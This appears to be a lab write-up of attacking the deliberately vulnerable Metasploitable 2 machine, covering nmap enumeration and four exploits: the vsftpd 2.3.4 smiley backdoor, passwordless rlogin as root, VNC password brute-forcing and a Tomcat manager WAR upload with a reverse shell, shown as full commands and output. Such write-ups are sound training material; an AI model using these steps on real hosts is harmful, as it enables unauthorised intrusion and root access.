@@ -1,0 +1,166 @@
+
+---
+
+Introduction
+
+Metasploitable 2 is a deliberately vulnerable Linux machine, essentially a sandbox designed to let you practice against real vulnerabilities in a safe environment. What makes it interesting — and honestly a bit overwhelming at first — is the sheer number of services running. This isn't a machine where you hunt for one hidden crack in the wall. The wall itself is made of cracks. The challenge here isn't finding a vulnerability, it's choosing which one to go after first.
+
+
+---
+
+Enumeration
+
+I started with the usual full-port scan to get a complete picture before diving into anything specific.
+
+nmap -p- --min-rate 10000 192.168.232.137
+
+PORT      STATE SERVICE  
+21/tcp    open  ftp  
+22/tcp    open  ssh  
+23/tcp    open  telnet  
+25/tcp    open  smtp  
+53/tcp    open  domain  
+80/tcp    open  http  
+111/tcp   open  rpcbind  
+139/tcp   open  netbios-ssn  
+445/tcp   open  microsoft-ds  
+512/tcp   open  exec  
+513/tcp   open  login  
+514/tcp   open  shell  
+1099/tcp  open  rmiregistry  
+1524/tcp  open  ingreslock  
+2049/tcp  open  nfs  
+2121/tcp  open  ccproxy-ftp  
+3306/tcp  open  mysql  
+3632/tcp  open  distccd  
+5432/tcp  open  postgresql  
+5900/tcp  open  vnc  
+6000/tcp  open  X11  
+6667/tcp  open  irc  
+8009/tcp  open  ajp13  
+8180/tcp  open  unknown
+
+The result was almost comical. Nearly 30 open ports. I saved the port list to a file so I could feed it into a service scan without retyping everything manually.
+
+cat ports | grep open | cut -d'/' -f1 > ports_filters
+
+Then I ran the detailed version scan against all those ports. Worth noting — I hit a syntax mistake trying to pass the file directly to -p, which obviously didn't work. After fixing that, the full service scan ran fine.
+
+nmap -p 21,22,23,25,53,80,111,139,445,512,513,514,1099,1524,2049,2121,3306,3632,5432,5900,6000,6667,8009,8180 -sCV 192.168.232.137
+
+The detailed scan confirmed what I suspected: this machine is running ancient, unpatched versions of almost everything. A few things immediately jumped out:
+
+vsftpd 2.3.4 on port 21 — this version has a notorious backdoor
+
+Samba 3.0.20 on port 445 — old enough to have critical flaws
+
+port 1524 identified as bindshell — already a root shell listening
+
+port 513 with rlogin service — no authentication by default
+
+VNC on 5900 — potentially with a weak or empty password
+
+Apache Tomcat 5.5 on port 8180 — with a Manager interface
+
+
+Seeing 1524/tcp open bindshell Metasploitable root shell in the scan output was almost funny. The machine is literally advertising that it has a pre-opened root shell. But let's work through the others properly.
+
+
+---
+
+Attack 1 — vsftpd 2.3.4 Backdoor (Port 21)
+
+The vsftpd 2.3.4 backdoor is one of the most well-known vulnerabilities in CTF circles. The story behind it is that in 2011, someone compromised the vsftpd source code repository and slipped in a backdoor: when a username ending with :) is sent during the FTP handshake, the daemon opens a root shell on port 6200.
+
+I first confirmed the trigger manually with telnet just to see the response:
+
+telnet 192.168.232.137 21
+
+220 (vsFTPd 2.3.4)  
+user backdoor:)  
+331 Please specify the password.
+
+The server accepted the smiley-face username without complaint. Then I let Metasploit handle the actual exploitation:
+
+msf6 > use exploit/unix/ftp/vsftpd_234_backdoor  
+msf6 exploit(unix/ftp/vsftpd_234_backdoor) > set rhost 192.168.232.137  
+msf6 exploit(unix/ftp/vsftpd_234_backdoor) > run
+
+[*] 192.168.232.137:21 - Banner: 220 (vsFTPd 2.3.4)  
+[*] 192.168.232.137:21 - USER: 331 Please specify the password.  
+[+] 192.168.232.137:21 - Backdoor service has been spawned, handling...  
+[+] 192.168.232.137:21 - UID: uid=0(root) gid=0(root)  
+[*] Found shell.  
+[*] Command shell session 1 opened (192.168.232.130:33255 -> 192.168.232.137:6200)
+
+Direct root shell. No privilege escalation needed — the backdoor spawns as root from the start.
+
+
+---
+
+Attack 2 — rlogin Unauthenticated Access (Port 513)
+
+Port 513 was running the rlogin service, which is a relic from an era when trust-based network authentication was considered acceptable. The idea was that certain hosts or users were simply "trusted" and could log in without a password. On Metasploitable 2, that trust is extended to everyone.
+
+rlogin -l root 192.168.232.137
+
+Last login: Wed Apr 22 08:22:32 EDT 2026 from :0.0 on pts/0  
+Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686  
+...  
+root@metasploitable:~#
+
+No password prompt. No challenge. Just an immediate root shell. The -l root flag tells rlogin to authenticate as the root user, and the service simply accepted it. This is what happens when security is treated as optional.
+
+
+---
+
+Attack 3 — VNC Weak Password (Port 5900)
+
+VNC was running on port 5900, and the version (protocol 3.3) is old enough that it's commonly found with default or trivially weak credentials. Rather than guessing manually, I used Metasploit's VNC login scanner to brute-force it:
+
+msf6 > use auxiliary/scanner/vnc/vnc_login  
+msf6 auxiliary(scanner/vnc/vnc_login) > set rhost 192.168.232.137  
+msf6 auxiliary(scanner/vnc/vnc_login) > run
+
+[+] 192.168.232.137:5900 - Login Successful: :password
+
+Password was literally password. Once I had that, connecting with vncviewer gave me a full graphical desktop session as root:
+
+vncviewer 192.168.232.137
+
+Authentication successful  
+Desktop name "root's X desktop (metasploitable:0)"
+
+A full GUI desktop. At that point you could interact with the machine graphically, which is a different kind of access than a shell — sometimes more useful for certain post-exploitation activities.
+
+
+---
+
+Attack 4 — Apache Tomcat Manager Upload (Port 8180)
+
+The Tomcat Manager interface on port 8180 is a classic target. If the manager is exposed and using default credentials, you can upload a malicious WAR file and get code execution. I used the Metasploit module for this:
+
+msf6 > use exploit/multi/http/tomcat_mgr_upload  
+msf6 exploit(multi/http/tomcat_mgr_upload) > set rhosts 192.168.232.137  
+msf6 exploit(multi/http/tomcat_mgr_upload) > set rport 8180  
+msf6 exploit(multi/http/tomcat_mgr_upload) > set HttpUsername tomcat  
+msf6 exploit(multi/http/tomcat_mgr_upload) > set HttpPassword tomcat  
+msf6 exploit(multi/http/tomcat_mgr_upload) > run
+
+[*] Started reverse TCP handler on 192.168.232.130:4444  
+[*] Retrieving session ID and CSRF token...  
+[*] Uploading and deploying U2XFja...  
+[*] Executing U2XFja...  
+[*] Undeploying U2XFja ...  
+[*] Exploit completed, but no session was created.
+
+The exploit uploaded and executed the WAR file, but the reverse connection didn't come back. This is a common issue that usually points to a network connectivity problem between the listener and the target — the payload executed on the server side, but the reverse TCP callback couldn't reach my listener. Worth revisiting with a bind payload or checking firewall rules, but the upload mechanism itself worked correctly.
+
+
+---
+
+Closing Thoughts
+
+Metasploitable 2 is essentially a living museum of every bad security practice from the late 2000s. What makes it genuinely educational is that each vulnerability here has a real-world backstory — vsftpd's backdoor was an actual supply chain attack, rlogin's trust model was a genuine design philosophy that aged terribly, and the VNC default password problem still shows up in production environments today.
+
+The machine doesn't teach you to be stealthy or creative — it teaches you to recognize the signatures of insecure configurations at a glance. After spending time with it, scanning a real target and seeing "vsftpd 2.3.4" or "Samba 3.0.20" in the output triggers an immediate reaction. That pattern recognition is what makes the exercise worthwhile.
